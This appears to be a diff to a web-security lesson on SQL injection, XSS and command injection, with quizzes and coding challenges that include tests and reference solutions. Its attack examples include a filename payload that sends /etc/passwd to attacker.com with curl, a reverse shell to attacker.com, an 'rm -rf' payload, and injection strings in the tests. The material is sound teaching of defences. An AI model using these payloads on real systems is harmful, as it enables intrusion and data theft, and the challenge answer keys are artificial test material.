@@ -25,6 +25,8 @@ app.get('/users', async (req, res) => {
 })
 ```
 
+**What this shows:**
+
 ```text
 ATTACK: SQL injection via the search parameter
 URL: GET /users?name=' OR '1'='1
@@ -54,7 +56,7 @@ EVEN MORE TARGETED:
 // FIX: parameterised queries (prepared statements)
 app.get('/users', async (req, res) => {
   const name = req.query.name   // still untrusted — but now handled safely
-  // The ? is a parameter placeholder — the database driver handles escaping
+  // The ? is a placeholder: the value travels separately from the SQL text
   const users = await db.query(
     'SELECT * FROM users WHERE name = ?',
     [name]   // parameters passed separately — never concatenated
@@ -62,6 +64,8 @@ app.get('/users', async (req, res) => {
   res.json(users)
 })
 ```
+
+**What this shows:**
 
 ```text
 WHY PARAMETERISED QUERIES ARE SAFE:
@@ -103,6 +107,8 @@ app.get('/search', (req, res) => {
   `)
 })
 ```
+
+**What this shows:**
 
 ```text
 XSS ATTACK TYPES:
@@ -159,6 +165,8 @@ app.get('/search', (req, res) => {
 })
 ```
 
+**What this shows:**
+
 ```text
 XSS DEFENCES:
   
@@ -169,7 +177,7 @@ XSS DEFENCES:
     ✗ NEVER use innerHTML with unsanitised user data
 
   CLIENT-SIDE (DOM):
-    ✓ Set element.textContent = userInput (automatically encodes)
+    ✓ Set element.textContent = userInput (the text is never parsed as HTML)
     ✗ NEVER: element.innerHTML = userInput (treats as HTML)
     ✗ NEVER: document.write(userInput)
     ✗ NEVER: eval(userInput)
@@ -183,6 +191,20 @@ XSS DEFENCES:
     Set-Cookie: session=abc123; HttpOnly; Secure; SameSite=Strict
     HttpOnly: JavaScript cannot read this cookie — XSS cannot steal it.
     This is why auth tokens should be HttpOnly cookies, not localStorage.
+```
+
+```check
+Why does a parameterised query stop SQL injection?
+- [x] The SQL text and the values travel separately; the database never parses a value as SQL, whatever characters it contains :: `' OR '1'='1` is just a strange email address.
+- [ ] It escapes quotes in the values :: Escaping is a different, more fragile technique.
+- [ ] It runs the query with fewer permissions :: Permissions limit damage; they don't stop injection.
+```
+
+```check
+Why isn't one `escapeHtml` function enough to stop all XSS?
+- [ ] It is enough, if it escapes `<` and `>` :: Not inside an attribute, a URL or a script.
+- [x] The right encoding depends on where the value goes: HTML text, an attribute, a URL, inside a `<script>`; `javascript:alert(1)` contains nothing HTML-escaping removes :: Encode for the context, and validate URLs by scheme.
+- [ ] XSS is only possible with `innerHTML` :: `href`, `src`, inline handlers and `eval` are all sinks too.
 ```
 
 ## Command Injection
@@ -203,6 +225,8 @@ app.post('/convert', (req, res) => {
 })
 ```
 
+**What this shows:**
+
 ```text
 ATTACK:
   filename = "input.jpg; cat /etc/passwd > /tmp/stolen.txt; curl attacker.com < /tmp/stolen.txt"
@@ -214,7 +238,7 @@ ATTACK:
   From there: escalate to reading environment variables (secrets), SSH keys, etc.
 
 MORE DANGEROUS:
-  filename = "$(rm -rf /)"     → deletes the entire filesystem
+  filename = "$(rm -rf ~)"     → deletes everything the server user can write to
   filename = "x; bash -i >& /dev/tcp/attacker.com/4444 0>&1"  → reverse shell
 ```
 
@@ -250,49 +274,179 @@ app.post('/convert', (req, res) => {
 
 ## Challenge: injection_defence
 
-Implement safe versions of vulnerable functions.
+Table and column names can't be sent as query parameters, so they must come from an **allowlist**; values always go in as parameters. Write `buildSafeQuery(tableName, filters)` and `safeHtmlText(text)`.
 
-```challenge
-function buildSafeQuery(tableName, filters) {
-  // tableName: MUST be from a whitelist — cannot be parameterised (table names can't be params)
-  // filters: { [column]: value } — all values must be parameterised
-  //
-  // WHITELIST of valid table names: ['users', 'orders', 'products']
-  // If tableName is not in the whitelist: throw Error('Invalid table name: X')
-  //
-  // Returns: { sql: string, params: any[] }
-  //   sql: a parameterised query like 'SELECT * FROM users WHERE email = ? AND status = ?'
-  //   params: the values in the same order as the ? placeholders
-  //
-  // Empty filters: return all rows ('SELECT * FROM tableName')
+The allowlist, as a constant `SCHEMA`: `users` (`id`, `email`, `status`, `created_at`), `orders` (`id`, `user_id`, `status`, `total`), `products` (`id`, `name`, `category`, `price`).
+
+- Unknown table: `Error('Invalid table name: X')`. Unknown column: `Error('Invalid column: X')`.
+- Each filter becomes `column = ?`, joined with ` AND `, values pushed to `params` in order. A `null` value becomes `column IS NULL` (no parameter); an array becomes `column IN (?, ?)` with one parameter per item, and an empty array throws `Error('Empty list for X')`.
+- Return `{ sql: 'SELECT * FROM users WHERE ...', params }`; no filters means no `WHERE`.
+
+`safeHtmlText` encodes `&`, `<`, `>`, `"` and `'` as `&amp;`, `&lt;`, `&gt;`, `&quot;` and `&#39;`. Encode `&` first, or you'll double-encode the others.
+
+**▶ Run Tests** calls your code with the inputs in the tests below and with others you can't see.
+
+```hint
+Look tables up with `Object.hasOwn(SCHEMA, tableName)`, so `'toString'` isn't a table.
+---
+Loop over `Object.entries(filters)`, pushing a clause string and its parameters for each; `value.map(() => '?').join(', ')` makes the `IN` list.
+---
+Chain the replacements in `safeHtmlText`, starting with `.replace(/&/g, '&amp;')`.
+```
+
+```challenge javascript
+function buildSafeQuery(tableName, filters = {}) {
+  // allowlisted names, parameterised values
 }
 
-function safeHtmlText(str) {
-  // Encodes str for safe insertion into HTML text content
-  // Must encode: & < > " '
-  // Returns the encoded string
+function safeHtmlText(text) {
+  // encode & < > " '
 }
 ```
 
 ```test
-// buildSafeQuery: valid table, no filters
-const q1 = buildSafeQuery('users', {})
-assert q1.sql === 'SELECT * FROM users' && q1.params.length === 0
+const errorOf = (fn) => { try { fn(); return 'no error' } catch (error) { return error.message } }
+assert buildSafeQuery('users', {}).sql === 'SELECT * FROM users' && buildSafeQuery('users', {}).params.length === 0
+const q = buildSafeQuery('orders', { status: 'pending', user_id: "42' OR '1'='1" })
+assert q.sql === 'SELECT * FROM orders WHERE status = ? AND user_id = ?' && q.params[1] === "42' OR '1'='1" && q.params.length === 2
+const list = buildSafeQuery('products', { category: ['tools', 'tech'], price: null })
+assert list.sql === 'SELECT * FROM products WHERE category IN (?, ?) AND price IS NULL' && list.params.join() === 'tools,tech'
+assert errorOf(() => buildSafeQuery('system_secrets', {})) === 'Invalid table name: system_secrets' && errorOf(() => buildSafeQuery('users', { 'email = email OR 1=1 --': 'x' })) === 'Invalid column: email = email OR 1=1 --' && errorOf(() => buildSafeQuery('toString', {})) === 'Invalid table name: toString'
+assert errorOf(() => buildSafeQuery('orders', { status: [] })) === 'Empty list for status'
+assert safeHtmlText(`<img src=x onerror="alert('hi')"> & more`) === '&lt;img src=x onerror=&quot;alert(&#39;hi&#39;)&quot;&gt; &amp; more' && safeHtmlText('Hello, world!') === 'Hello, world!' && safeHtmlText('&lt;') === '&amp;lt;'
+```
 
-// buildSafeQuery: filters become ? placeholders, never inlined values
-const q2 = buildSafeQuery('orders', { status: 'pending', user_id: '42' })
-assert q2.sql.includes('status = ?') && q2.sql.includes('user_id = ?') && q2.params.includes('pending')
+```solution
+const SCHEMA = {
+  users: ['id', 'email', 'status', 'created_at'],
+  orders: ['id', 'user_id', 'status', 'total'],
+  products: ['id', 'name', 'category', 'price'],
+}
 
-// buildSafeQuery: table name outside the whitelist is rejected, not interpolated
-let threw = false
-let message = ''
-try { buildSafeQuery('system_secrets', {}) } catch(e) { threw = true; message = e.message }
-assert threw && message.includes('Invalid table name')
+function buildSafeQuery(tableName, filters = {}) {
+  if (!Object.hasOwn(SCHEMA, tableName)) throw new Error(`Invalid table name: ${tableName}`)
+  const clauses = []
+  const params = []
 
-// safeHtmlText: encodes dangerous characters
-const encoded = safeHtmlText('<script>alert("XSS")</script>')
-assert !encoded.includes('<') && !encoded.includes('>') && encoded.includes('&lt;')
+  for (const [column, value] of Object.entries(filters)) {
+    if (!SCHEMA[tableName].includes(column)) throw new Error(`Invalid column: ${column}`)
+    if (value === null) {
+      clauses.push(`${column} IS NULL`)
+    } else if (Array.isArray(value)) {
+      if (value.length === 0) throw new Error(`Empty list for ${column}`)
+      clauses.push(`${column} IN (${value.map(() => '?').join(', ')})`)
+      params.push(...value)
+    } else {
+      clauses.push(`${column} = ?`)
+      params.push(value)
+    }
+  }
 
-// safeHtmlText: safe input passes through unchanged
-assert safeHtmlText('Hello, world!') === 'Hello, world!'
+  const where = clauses.length > 0 ? ` WHERE ${clauses.join(' AND ')}` : ''
+  return { sql: `SELECT * FROM ${tableName}${where}`, params }
+}
+
+function safeHtmlText(text) {
+  return String(text)
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;')
+    .replace(/'/g, '&#39;')
+}
+```
+
+## Challenge: safe_link
+
+A user's profile has a "website" field shown as `<a href="...">`. HTML-escaping it doesn't help: `javascript:alert(document.cookie)` has nothing to escape and runs when clicked. Write `safeLink(url)`: return the trimmed URL if it's safe, else `'about:blank'`.
+
+- Safe: `http:`, `https:` and `mailto:` URLs, and relative URLs like `/profile/7` or `page.html#top`.
+- Everything else is unsafe: `javascript:`, `data:`, `vbscript:`, anything that isn't a string.
+- Attackers dodge naive checks: `' JaVaScRiPt:alert(1)'`, or a tab or newline in the middle of the scheme (`'java\tscript:'`), which browsers silently remove. Don't fight them with patterns: parse the URL the way the browser does, with `new URL(url, base)`, and check its `protocol` against an **allowlist**.
+
+**▶ Run Tests** calls your code with the inputs in the tests below and with others you can't see.
+
+```hint
+`new URL(trimmed, 'https://placeholder.invalid')` resolves relative URLs against the dummy base, so they come out as `https:`.
+---
+The URL parser lower-cases the scheme and strips tabs and newlines, exactly like the browser. Check `['http:', 'https:', 'mailto:'].includes(parsed.protocol)`.
+---
+Wrap the parse in `try`/`catch`: a string the parser rejects is unsafe.
+```
+
+```challenge javascript
+function safeLink(url) {
+  // the trimmed URL if its scheme is allowed, else 'about:blank'
+}
+```
+
+```test
+assert safeLink('https://example.com/a?b=1') === 'https://example.com/a?b=1' && safeLink('/profile/7') === '/profile/7' && safeLink('mailto:ada@example.com') === 'mailto:ada@example.com'
+assert safeLink('javascript:alert(1)') === 'about:blank' && safeLink(' JaVaScRiPt:alert(1)') === 'about:blank'
+assert safeLink('java\tscript:alert(1)') === 'about:blank' && safeLink('java\nscript:alert(1)') === 'about:blank'
+assert safeLink('data:text/html,<script>alert(1)</script>') === 'about:blank' && safeLink('vbscript:msgbox(1)') === 'about:blank' && safeLink(42) === 'about:blank'
+assert safeLink('  https://example.com  ') === 'https://example.com' && safeLink('page.html#top') === 'page.html#top'
+```
+
+```solution
+const SAFE_PROTOCOLS = ['http:', 'https:', 'mailto:']
+
+function safeLink(url) {
+  if (typeof url !== 'string') return 'about:blank'
+  const trimmed = url.trim()
+  try {
+    const parsed = new URL(trimmed, 'https://placeholder.invalid')
+    return SAFE_PROTOCOLS.includes(parsed.protocol) ? trimmed : 'about:blank'
+  } catch {
+    return 'about:blank'
+  }
+}
+```
+
+## Challenge: safe_command_args
+
+An image service resizes uploads with an external program. Building a shell string like `convert ${filename} -resize ${width}x out/${filename}` hands the shell `photo.jpg; rm -rf /`. The fix is to pass an **array** of arguments to `execFile` (no shell at all) and to validate each one.
+
+Write `buildConvertArgs(filename, width)`, returning `[filename, '-resize', '<width>x', 'out/<filename>']`:
+
+- `filename`: letters, digits, `_`, `.` and `-` only, not starting with `-` or `.`, and no `..`. Else `Error('Invalid filename')`. A name starting with `-` is **option injection**: even without a shell, `-rf` or `--output=/etc/passwd` would be read as a flag.
+- `width`: an integer from 1 to 4000 (a number, not the string `'300'`). Else `Error('Invalid width')`.
+
+**▶ Run Tests** calls your code with the inputs in the tests below and with others you can't see.
+
+```hint
+One pattern does most of the filename work: `/^[A-Za-z0-9_][A-Za-z0-9_.-]*$/`. Its first character class leaves out `-` and `.`.
+---
+Add a separate check for `..`; the pattern alone allows `a..b`.
+---
+`Number.isInteger(width)` is false for `'300'`, `2.5` and `NaN`.
+```
+
+```challenge javascript
+function buildConvertArgs(filename, width) {
+  // validated argument array for execFile
+}
+```
+
+```test
+const errorOf = (fn) => { try { fn(); return 'no error' } catch (error) { return error.message } }
+const args = buildConvertArgs('holiday_2024.jpg', 800)
+assert Array.isArray(args) && args.join(' ') === 'holiday_2024.jpg -resize 800x out/holiday_2024.jpg'
+assert errorOf(() => buildConvertArgs('photo.jpg; rm -rf /', 800)) === 'Invalid filename' && errorOf(() => buildConvertArgs('photo$(whoami).jpg', 800)) === 'Invalid filename'
+assert errorOf(() => buildConvertArgs('-rf', 800)) === 'Invalid filename' && errorOf(() => buildConvertArgs('--output=x', 800)) === 'Invalid filename'
+assert errorOf(() => buildConvertArgs('../secret.jpg', 800)) === 'Invalid filename' && errorOf(() => buildConvertArgs('a..b.jpg', 800)) === 'Invalid filename' && errorOf(() => buildConvertArgs('.env', 800)) === 'Invalid filename'
+assert errorOf(() => buildConvertArgs('a.jpg', '300')) === 'Invalid width' && errorOf(() => buildConvertArgs('a.jpg', 0)) === 'Invalid width' && errorOf(() => buildConvertArgs('a.jpg', 4001)) === 'Invalid width' && errorOf(() => buildConvertArgs('a.jpg', 2.5)) === 'Invalid width'
+assert buildConvertArgs('a.jpg', 4000)[2] === '4000x' && errorOf(() => buildConvertArgs(['a.jpg'], 10)) === 'Invalid filename'
+```
+
+```solution
+const SAFE_FILENAME = /^[A-Za-z0-9_][A-Za-z0-9_.-]*$/
+
+function buildConvertArgs(filename, width) {
+  if (typeof filename !== 'string' || !SAFE_FILENAME.test(filename) || filename.includes('..')) {
+    throw new Error('Invalid filename')
+  }
+  if (!Number.isInteger(width) || width < 1 || width > 4000) throw new Error('Invalid width')
+  return [filename, '-resize', `${width}x`, `out/${filename}`]
+}
 ```
